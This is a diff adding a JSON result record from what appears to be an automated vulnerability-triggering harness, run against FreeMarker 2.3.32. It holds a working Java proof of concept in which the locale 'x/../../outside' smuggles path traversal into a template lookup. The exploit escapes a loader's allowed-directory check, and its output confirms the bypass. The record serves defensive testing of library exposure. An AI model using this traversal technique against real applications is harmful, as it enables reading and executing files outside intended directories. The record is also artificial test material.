@@ -1,0 +1,57 @@
+{
+ "eid": "jeecg-freemarker-2.3.34",
+ "component": "org.freemarker:freemarker",
+ "version": "2.3.32",
+ "fixed": "2.3.35",
+ "verdict": "triggered",
+ "attempts": [
+  {
+   "eid": "jeecg-freemarker-2.3.34",
+   "attempt": 1,
+   "usage": {
+    "completion_tokens": 35982,
+    "completion_tokens_details": {
+     "reasoning_tokens": 34495,
+     "text_tokens": 1486
+    },
+    "prompt_tokens": 1914,
+    "prompt_tokens_details": {
+     "cached_tokens": 512,
+     "image_tokens": 0,
+     "text_tokens": 1914
+    },
+    "total_tokens": 37896
+   },
+   "finish_reason": "stop",
+   "elapsed": 218.5,
+   "plan": {
+    "surface": "freemarker.template.Configuration.getTemplate with localized lookup enabled and an attacker-controlled Locale, backed by a custom TemplateLoader that enforces a path prefix",
+    "files": [
+     {
+      "path": "Main.java",
+      "content": "import freemarker.cache.TemplateLoader;\nimport freemarker.template.Configuration;\nimport freemarker.template.Template;\nimport java.io.*;\nimport java.nio.charset.Charset;\nimport java.nio.charset.StandardCharsets;\nimport java.nio.file.*;\nimport java.util.*;\n\npublic class Main {\n    static List<String> requested = new ArrayList<>();\n    static class NaiveLoader implements TemplateLoader {\n        final Path base;\n        NaiveLoader(Path base) { this.base = base; }\n        public Object findTemplateSource(String name) throws IOException {\n            requested.add(String.valueOf(name));\n            if (name == null || !name.startsWith(\"allowed/\")) return null;\n            Path p = base.resolve(name).normalize();\n            if (Files.isRegularFile(p)) return p;\n            return null;\n        }\n        public long getLastModified(Object src) {\n            try { return Files.getLastModifiedTime((Path) src).toMillis(); } catch (Exception e) { return 0L; }\n        }\n        public Reader getReader(Object src, String encoding) throws IOException {\n            Charset cs = encoding == null ? StandardCharsets.UTF_8 : Charset.forName(encoding);\n            return Files.newBufferedReader((Path) src, cs);\n        }\n        public void closeTemplateSource(Object src) {}\n    }\n    static String process(Template t) throws Exception {\n        StringWriter w = new StringWriter();\n        t.process(new HashMap<String,Object>(), w);\n        return w.toString();\n    }\n    public static void main(String[] args) {\n        String result = \"NO_FAULT\";\n        String libVersion = \"unknown\";\n        try { libVersion = Configuration.getVersion().toString(); } catch (Throwable e) { }\n        System.out.println(\"LIBVERSION=\" + libVersion);\n        try {\n            Path base = Files.createTempDirectory(\"fm-locale-\");\n            Path allowed = base.resolve(\"allowed\");\n            Files.createDirectories(allowed);\n            Path outside = base.resolve(\"outside.ftl\");\n            Files.writeString(outside, \"OUTSIDE_MARKER ${7*7}\");\n            Locale evil = new Locale(\"x/../../outside\", \"\", \"\");\n            System.out.println(\"EVIL_LOCALE=\" + evil.toString());\n\n            NaiveLoader loader = new NaiveLoader(base);\n            Configuration cfg = new Configuration(Configuration.VERSION_2_3_32);\n            cfg.setTemplateLoader(loader);\n            cfg.setLocalizedLookup(true);\n            cfg.setDefaultEncoding(\"UTF-8\");\n            cfg.setLocale(evil);\n            try {\n                Template t = cfg.getTemplate(\"allowed/dummy.ftl\", \"UTF-8\");\n                if (t != null) {\n                    String out = process(t);\n                    System.out.println(\"CUSTOM_OUTPUT=\" + out);\n                    if (out.contains(\"OUTSIDE_MARKER\") || out.contains(\"49\")) {\n                        result = \"LIMIT_BYPASSED\";\n                        System.out.println(\"OBSERVED=custom_loader_prefix_bypassed\");\n                    }\n                }\n            } catch (Throwable e) {\n                String msg = String.valueOf(e.getMessage());\n                System.out.println(\"CUSTOM_GET_ERROR=\" + e.getClass().getName() + \": \" + msg);\n                if (e.getClass().getName().contains(\"MalformedTemplateName\") || msg.contains(\"outside\") || msg.contains(\"not under\")) {\n                    result = \"BLOCKED_BY_LIBRARY\";\n                }\n            }\n\n            if (!result.equals(\"LIMIT_BYPASSED\")) {\n                Configuration cfg2 = new Configuration(Configuration.VERSION_2_3_32);\n                cfg2.setDirectoryForTemplateLoading(allowed.toFile());\n                cfg2.setLocalizedLookup(true);\n                cfg2.setDefaultEncoding(\"UTF-8\");\n                cfg2.setLocale(evil);\n                try {\n                    Template t2 = cfg2.getTemplate(\"dummy.ftl\", \"UTF-8\");\n                    String out2 = process(t2);\n                    System.out.println(\"FILE_OUTPUT=\" + out2);\n                    if (out2.contains(\"OUTSIDE_MARKER\") || out2.contains(\"49\")) {\n                        result = \"LIMIT_BYPASSED\";\n                        System.out.println(\"OBSERVED=file_loader_traversal\");\n                    }\n                } catch (Throwable e) {\n                    String msg = String.valueOf(e.getMessage());\n                    System.out.println(\"FILE_GET_ERROR=\" + e.getClass().getName() + \": \" + msg);\n                    if (e.getClass().getName().contains(\"MalformedTemplateName\") || msg.contains(\"outside\") || msg.contains(\"not under\")) {\n                        result = \"BLOCKED_BY_LIBRARY\";\n                    }\n                }\n            }\n        } catch (Throwable e) {\n            System.out.println(\"SETUP_ERROR=\" + e.getClass().getName() + \": \" + e.getMessage());\n        } finally {\n            System.out.println(\"REQUESTED_NAMES=\" + String.join(\"|\", requested));\n            System.out.println(\"RESULT=\" + result);\n        }\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "Main"
+    },
+    "expect": {
+     "fault_token": "LIMIT_BYPASSED",
+     "why": "FreeMarker 2.3.32 localized lookup appends the attacker-controlled Locale string (containing ../) to the template name, so a custom loader that only checks an allowed/ prefix resolves the path outside its allowed directory and FreeMarker processes the outside template."
+    },
+    "rationale": "The downstream code uses Configuration.getTemplate and custom TemplateLoader/StringTemplateLoader without disabling localized lookup. The program sets a malicious Locale, calls getTemplate, and uses a prefix-restricted custom loader plus built-in FileTemplateLoader; it reports LIMIT_BYPASSED only if the outside template is actually loaded and processed."
+   },
+   "rc": 0,
+   "elapsed_run": 0.8,
+   "stdout": "LIBVERSION=2.3.32\r\nEVIL_LOCALE=x/../../outside\r\nCUSTOM_OUTPUT=OUTSIDE_MARKER 49\r\nOBSERVED=custom_loader_prefix_bypassed\r\nREQUESTED_NAMES=allowed/dummy_x/../../outside.ftl\r\nRESULT=LIMIT_BYPASSED\r\n",
+   "stderr": "",
+   "grade": "fault",
+   "token": "LIMIT_BYPASSED",
+   "why": "the program reported an adverse effect"
+  }
+ ],
+ "token": "LIMIT_BYPASSED",
+ "attempt_used": 1,
+ "wall_s": 219.3
+}
